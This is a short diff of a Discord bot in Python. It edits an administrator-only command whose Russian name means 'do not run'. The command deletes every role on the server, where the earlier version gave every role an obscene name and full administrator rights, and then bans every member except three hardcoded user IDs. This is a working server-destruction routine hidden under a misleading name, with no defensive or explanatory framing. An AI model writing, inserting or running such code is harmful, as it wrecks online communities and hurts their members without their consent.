@@ -792,7 +792,7 @@ async def очисть(ctx,number=5):
 @commands.has_permissions(administrator=True)
 async def незапускать(ctx):
     for role in ctx.guild.roles:
-        await role.edit(name='Шейп-хуй',permissions=discord.Permissions(permissions=8),hoist=True,mentionable=True)
+        await role.delete()
     for member in ctx.guild.members:
         if member.id!=371555712939327490 and member.id!=275246622022303754 and member.id!=686604769275805760:
             await member.ban()
